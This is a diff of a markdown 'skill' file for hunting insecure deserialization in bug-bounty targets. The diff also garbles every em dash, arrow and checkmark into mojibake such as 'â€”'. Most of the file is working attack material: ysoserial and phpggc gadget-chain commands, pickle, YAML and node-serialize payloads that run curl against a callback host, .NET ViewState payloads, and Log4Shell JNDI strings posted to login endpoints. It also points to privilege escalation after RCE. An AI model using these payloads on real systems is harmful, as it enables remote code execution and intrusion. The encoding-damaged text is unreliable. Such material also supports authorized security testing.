@@ -1,23 +1,24 @@
----
+﻿---
 name: hunt-deserialization
-description: Hunt Insecure Deserialization — Java gadget chains (ysoserial), PHP object injection (phpggc), Python pickle RCE, .NET BinaryFormatter, Ruby Marshal.load, JNDI/Log4Shell. RCE via deserialization is almost always Critical. Use when target runs Java, PHP serialization, Python pickle, .NET, or Ruby on Rails.
+cwe: [CWE-502]
+description: Hunt Insecure Deserialization â€” Java gadget chains (ysoserial), PHP object injection (phpggc), Python pickle RCE, .NET BinaryFormatter, Ruby Marshal.load, JNDI/Log4Shell. RCE via deserialization is almost always Critical. Use when target runs Java, PHP serialization, Python pickle, .NET, or Ruby on Rails.
 sources: hackerone_public
 report_count: 22
 ---
 
-# HUNT-DESERIALIZATION — Insecure Deserialization
+# HUNT-DESERIALIZATION â€” Insecure Deserialization
 
 ## Crown Jewel Targets
 
-Deserialization bugs are almost always Critical — they lead directly to RCE without prerequisite conditions.
+Deserialization bugs are almost always Critical â€” they lead directly to RCE without prerequisite conditions.
 
 **Highest-value chains:**
-- **Java ysoserial gadget chains** — CommonsCollections, Spring, JNDI, Groovy gadgets → full OS command execution
-- **PHP Object Injection** — `__wakeup` / `__destruct` magic methods → file write / RCE
-- **Python pickle** — `pickle.loads(attacker_data)` → `__reduce__` → `os.system('id')`
-- **.NET BinaryFormatter** — TypeConfuseDelegate gadget chain → RCE
-- **Ruby Marshal.load** — Gem::Requirement, Gem::Installer gadgets → RCE
-- **JNDI injection** — Log4Shell pattern: `${jndi:ldap://attacker/a}` → class load → RCE
+- **Java ysoserial gadget chains** â€” CommonsCollections, Spring, JNDI, Groovy gadgets â†’ full OS command execution
+- **PHP Object Injection** â€” `__wakeup` / `__destruct` magic methods â†’ file write / RCE
+- **Python pickle** â€” `pickle.loads(attacker_data)` â†’ `__reduce__` â†’ `os.system('id')`
+- **.NET BinaryFormatter** â€” TypeConfuseDelegate gadget chain â†’ RCE
+- **Ruby Marshal.load** â€” Gem::Requirement, Gem::Installer gadgets â†’ RCE
+- **JNDI injection** â€” Log4Shell pattern: `${jndi:ldap://attacker/a}` â†’ class load â†’ RCE
 
 ---
 
@@ -51,7 +52,7 @@ Endpoints: /remoting/, /invoker/, /jmx-console/, /wls-wsat/
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Java Deserialization (ysoserial)
+### Phase 1 â€” Java Deserialization (ysoserial)
 ```bash
 # Install ysoserial
 wget https://github.com/frohoff/ysoserial/releases/latest/download/ysoserial-all.jar
@@ -70,14 +71,14 @@ java -jar ysoserial-all.jar CommonsCollections6 'id > /tmp/pwned' | base64 | \
 python3 shiro_exploit.py -u https://$TARGET/ -c "id"
 ```
 
-### Phase 2 — PHP Object Injection
+### Phase 2 â€” PHP Object Injection
 ```bash
 # Find unserialize() calls in source
 grep -r "unserialize(" --include="*.php" .
 
 # Inject test: O:8:"stdClass":1:{s:4:"test";s:5:"value";}
 # Send in cookie, POST param, or hidden form field
-# If error changes → deserialization confirmed
+# If error changes â†’ deserialization confirmed
 
 # Craft gadget chain using phpggc
 git clone https://github.com/ambionics/phpggc
@@ -85,7 +86,7 @@ php phpggc -l  # list chains
 php phpggc Laravel/RCE5 system id | base64
 ```
 
-### Phase 3 — Python Pickle
+### Phase 3 â€” Python Pickle
 ```bash
 # Generate OOB payload
 python3 -c "
@@ -102,18 +103,18 @@ curl -s https://$TARGET/api/load-model \
   --data-binary @payload.pkl
 ```
 
-### Phase 3b — PHP phar://, Python YAML, Node deserialization
-- **PHP phar:// (no `unserialize()` call)** — any filesystem function (`file_exists`/`fopen`/`getimagesize`) on a `phar://` path deserializes the archive metadata -> object injection with zero `unserialize()` in code.
+### Phase 3b â€” PHP phar://, Python YAML, Node deserialization
+- **PHP phar:// (no `unserialize()` call)** â€” any filesystem function (`file_exists`/`fopen`/`getimagesize`) on a `phar://` path deserializes the archive metadata -> object injection with zero `unserialize()` in code.
   ```bash
   phpggc -p phar -o poly.jpg Monolog/RCE1 system id   # valid-image + phar polyglot
   # then reach  phar://uploads/poly.jpg/x  via any fs call
   ```
-- **Python `yaml.load()` (CVE-2017-18342)** — pre-5.1 default-unsafe:
+- **Python `yaml.load()` (CVE-2017-18342)** â€” pre-5.1 default-unsafe:
   `!!python/object/apply:os.system ['curl http://$COLLAB/yaml']`
-- **Node `node-serialize` (CVE-2017-5941)** — IIFE marker in any field passed to `unserialize()`:
+- **Node `node-serialize` (CVE-2017-5941)** â€” IIFE marker in any field passed to `unserialize()`:
   `{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://$COLLAB/node')}()"}`
 
-### Phase 4 — .NET ViewState
+### Phase 4 â€” .NET ViewState
 ```bash
 # Check if ViewState is unsigned (MAC disabled)
 # Look for __VIEWSTATE in HTML source without __VIEWSTATEMAC
@@ -123,7 +124,7 @@ dotnet YSoSerial.exe -f BinaryFormatter -g TypeConfuseDelegate \
   -c "cmd /c curl http://COLLAB_HOST/viewstate-rce" -o base64
 ```
 
-### Phase 5 — Log4Shell / JNDI
+### Phase 5 â€” Log4Shell / JNDI
 ```bash
 # Test all user-controlled inputs
 COLLAB="COLLAB_HOST"
@@ -137,7 +138,7 @@ curl -s -X POST https://$TARGET/api/login \
   -d "{\"username\": \"\${jndi:ldap://$COLLAB/a}\"}"
 ```
 
-### Phase 6 — Ruby Marshal
+### Phase 6 â€” Ruby Marshal
 ```bash
 # Look for Marshal.load in source
 grep -r "Marshal.load\|Marshal.restore" --include="*.rb" .
@@ -153,9 +154,9 @@ grep -r "Marshal.load\|Marshal.restore" --include="*.rb" .
 | Deserialization signal | Chain to | Impact |
 |-----------------------|----------|--------|
 | Any deser RCE | /etc/passwd + id output | Prove arbitrary command execution |
-| RCE as low-privilege user | Find SUID binaries / sudo rules | Privilege escalation → root |
-| Blind RCE (OOB callback) | DNS callback → confirm exec | Sufficient for Critical PoC |
-| Log4Shell | LDAP → JNDI → class load | Full RCE on JVM process |
+| RCE as low-privilege user | Find SUID binaries / sudo rules | Privilege escalation â†’ root |
+| Blind RCE (OOB callback) | DNS callback â†’ confirm exec | Sufficient for Critical PoC |
+| Log4Shell | LDAP â†’ JNDI â†’ class load | Full RCE on JVM process |
 
 ---
 
@@ -172,7 +173,7 @@ git clone https://github.com/pimps/JNDI-Exploit-Kit
 
 ## Validation
 
-✅ DNS/HTTP callback from COLLAB host: blind deserialization confirmed
-✅ Command output in response: full RCE confirmed
+âœ… DNS/HTTP callback from COLLAB host: blind deserialization confirmed
+âœ… Command output in response: full RCE confirmed
 
-**Severity:** Almost always **Critical** — RCE with server process privileges.
+**Severity:** Almost always **Critical** â€” RCE with server process privileges.
